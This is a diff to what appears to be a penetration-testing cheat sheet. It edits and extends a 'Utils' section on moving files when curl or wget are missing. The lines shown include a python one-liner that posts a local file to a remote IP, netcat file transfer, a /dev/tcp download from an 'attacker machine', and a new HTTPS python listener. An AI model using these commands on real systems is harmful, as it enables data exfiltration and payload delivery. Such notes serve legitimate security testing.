@@ -310,13 +310,13 @@ Display only specified fields:
 
 ## Utils
 
-Send http request with python3, useful when curl is unavailable:
+Send http request with `python3`, useful when `curl` is unavailable:
 
 ```shell
 python3 -c "import requests; files={'file': open('res','r')}; requests.post('[http://192.168.56.108:8000',](http://192.168.56.108:8000',) files=files)"
 ```
 
-Send file through NC:
+Send file through `nc`:
 
 ```shell
 // Receiver
@@ -326,7 +326,7 @@ nc -lvnp 1234 > something.zip
 cat something.zip | netcat server.ip.here 1234
 ```
 
-Transfer files using raw HTTP requests when no wget, curl or ssh is not available:
+Transfer files using raw HTTP requests when no `wget`, `curl` or `ssh` is not available:
 
 ```shell
 # on the attacker machine
@@ -336,6 +336,12 @@ python -m http.server [<port>]
 exec 3<> /dev/tcp/<attacker ip>/<attacker port>
 echo -e "GET /<filename> HTTP/1.1\r\nHost: <attacker ip>\r\nConnection: close\r\n\r\n" >&3
 cat <&3 > <filename>
+```
+
+Setup a HTTPS `python` listener:
+
+```shell
+openssl req -new -x509 -keyout key.pem -out server.pem -days 365 -nodes -subj "/CN=localhost" && python -m http.server --tls-cert server.pem --tls-key key.pem && rm key.pem server.pem
 ```
 
 
